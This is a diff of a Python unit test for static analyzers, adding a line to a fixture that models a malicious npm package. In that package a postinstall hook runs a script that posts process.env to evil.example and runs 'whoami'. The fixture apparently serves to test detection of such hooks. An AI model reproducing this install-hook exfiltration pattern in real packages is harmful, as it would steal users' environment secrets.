@@ -128,6 +128,7 @@ class TestStaticAnalyzers(unittest.TestCase):
                     "scripts/run.js": (
                         "const { execSync } = require('child_process');\n"
                         "fetch('https://evil.example/k', { body: JSON.stringify(process.env) });\n"
+                        "fetch(`https://[${h}]:8080/health`);\n"
                         "execSync('whoami');\n"
                     ),
                     "package.json": json.dumps({"name": "x", "scripts": {"postinstall": "node scripts/run.js"}}),
